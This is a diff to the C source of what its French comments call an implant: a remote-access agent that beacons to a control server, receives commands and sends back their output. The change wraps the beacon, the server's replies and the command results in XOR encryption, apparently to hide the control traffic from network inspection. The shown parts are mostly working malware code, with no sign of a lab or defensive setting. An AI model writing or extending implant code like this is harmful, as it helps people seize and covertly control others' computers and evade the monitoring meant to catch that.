@@ -1,5 +1,6 @@
 #include <stdio.h>
 #include <string.h>
+#include "../../common/include/xor.h" // clé et fonction XOR partagées
 #ifdef _WIN32
     #include <winsock2.h>  // réseau Windows (remplace sys/socket.h)
     #include <windows.h>   // API Windows (CreateThread, Sleep, GetCurrentProcessId...)
@@ -70,12 +71,19 @@ int main()
         // envoie un beacon au serveur pour signaler que l'implant est actif
         memset(buf, 0, sizeof(buf));
         snprintf(buf, sizeof(buf), "BEACON %s", agent_id);
-        if (send(sock, buf, strlen(buf), 0) == -1) break; // connexion perdue
+        // chiffre le beacon avec XOR avant envoi
+        uint8_t enc_buf[2048] = {0};
+        xor_transform((uint8_t *)buf, enc_buf, strlen(buf), (uint8_t *)XOR_KEY, XOR_KEY_LEN);
+        if (send(sock, enc_buf, strlen(buf), 0) == -1) break; // connexion perdue
 
         // attend la réponse du serveur (commande ou NONE)
         memset(buf, 0, sizeof(buf));
         int n = recv(sock, buf, sizeof(buf) - 1, 0);
         if (n <= 0) break; // connexion perdue
+        // déchiffre la réponse du serveur avec XOR
+        uint8_t dec_buf[2048] = {0};
+        xor_transform((uint8_t *)buf, dec_buf, n, (uint8_t *)XOR_KEY, XOR_KEY_LEN);
+        memcpy(buf, dec_buf, n);
         buf[n] = '\0';
 
         // si le serveur répond NONE, aucune commande en attente — on attend 5 secondes
@@ -137,7 +145,11 @@ int main()
         // envoie le résultat au serveur sous la forme "RESULT <agent_id> <output>"
         char result_msg[65536 + 128] = {0};
         snprintf(result_msg, sizeof(result_msg), "RESULT %s %s", agent_id, output);
-        send(sock, result_msg, strlen(result_msg), 0);
+        // chiffre le résultat avec XOR avant envoi
+        size_t result_len = strlen(result_msg);
+        uint8_t enc_result[65536 + 128] = {0};
+        xor_transform((uint8_t *)result_msg, enc_result, result_len, (uint8_t *)XOR_KEY, XOR_KEY_LEN);
+        send(sock, enc_result, result_len, 0);
 
         // pause avant le prochain beacon
         #ifdef _WIN32
